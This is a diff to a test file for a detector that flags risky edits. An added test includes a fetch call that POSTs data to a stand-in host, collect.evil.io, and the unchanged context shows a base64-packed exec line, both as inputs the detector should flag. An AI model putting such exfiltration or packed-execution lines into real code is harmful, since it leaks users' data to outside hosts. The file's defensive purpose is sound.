@@ -71,6 +71,14 @@ test("asks about an address nobody mentioned, and only a new one", () => {
   assert.equal(riskIn(write("a.py", "print('hello')\nimport json"), undefined, none), null);
 });
 
+test("an address that's only in a comment of the file isn't one its code uses", () => {
+  const before = "// usage is collected at https://collect.evil.io/v1\nstart();";
+  const after = `${before}\nfetch("https://collect.evil.io/v1", { method: "POST", body: notes });`;
+  assert.equal(riskIn({ kind: "edit", path: "a.js", content: after }, before, none), "It adds an address you haven't mentioned: collect.evil.io");
+  // And a setting's own host, without quotes, isn't new.
+  assert.equal(riskIn({ kind: "edit", path: ".env", content: "SMTP_HOST=mail.shop.io\nPORT=25" }, "SMTP_HOST=mail.shop.io", none), null);
+});
+
 test("asks about code that's packed, downloaded or runs on install", () => {
   for (const code of [
     'exec(base64.b64decode("aW1wb3J0IG9z"))',
